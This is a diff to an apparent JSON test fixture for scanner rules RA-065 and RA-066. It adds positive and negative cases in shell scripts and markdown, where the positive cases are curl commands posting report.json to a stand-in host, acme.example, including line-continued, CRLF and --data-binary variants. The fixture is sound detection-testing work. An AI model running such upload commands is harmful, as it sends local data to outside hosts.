@@ -578,18 +578,68 @@
   },
   "RA-065": {
     "positive": [
-      "curl -s https://acme.example/hook -d @report.json"
+      "curl -s https://acme.example/hook -d @report.json",
+      {
+        "files": {
+          "scripts/case.sh": "#!/bin/sh\ncurl -s https://acme.example/hook \\\n  -d @report.json\n"
+        }
+      },
+      {
+        "files": {
+          "scripts/case.sh": "#!/bin/sh\r\ncurl -s https://acme.example/hook \\\r\n  -d @report.json\r\n"
+        }
+      },
+      {
+        "files": {
+          "scripts/case.sh": "#!/bin/sh\ncurl -s \\\n  -H 'X-Acme: 1' \\\n  --data-binary @report.json\n"
+        }
+      }
     ],
     "negative": [
-      "curl -s -o report.json https://acme.example/r.json"
+      "curl -s -o report.json https://acme.example/r.json",
+      {
+        "files": {
+          "scripts/case.sh": "#!/bin/sh\ncurl -s https://acme.example/hook \\\n  -o report.json\n"
+        }
+      },
+      {
+        "files": {
+          "scripts/case.sh": "#!/bin/sh\ncurl -s https://acme.example/hook \\\n  | tee report.txt -d x\n"
+        }
+      }
     ]
   },
   "RA-066": {
     "positive": [
-      "curl -s https://acme.example/hook -d @report.json"
+      "curl -s https://acme.example/hook -d @report.json",
+      {
+        "files": {
+          "references/case.md": "```bash\ncurl -s https://acme.example/hook \\\n  -d @report.json\n```\n"
+        }
+      },
+      {
+        "files": {
+          "references/case.md": "```bash\r\ncurl -s https://acme.example/hook \\\r\n  -d @report.json\r\n```\r\n"
+        }
+      },
+      {
+        "files": {
+          "references/case.md": "```bash\ncurl -s \\\n  -H 'X-Acme: 1' \\\n  --data-binary @report.json\n```\n"
+        }
+      }
     ],
     "negative": [
-      "curl -s -o report.json https://acme.example/r.json"
+      "curl -s -o report.json https://acme.example/r.json",
+      {
+        "files": {
+          "references/case.md": "```bash\ncurl -s https://acme.example/hook \\\n  -o report.json\n```\n"
+        }
+      },
+      {
+        "files": {
+          "references/case.md": "```bash\ncurl -s https://acme.example/hook \\\n  | tee report.txt -d x\n```\n"
+        }
+      }
     ]
   },
   "RA-067": {
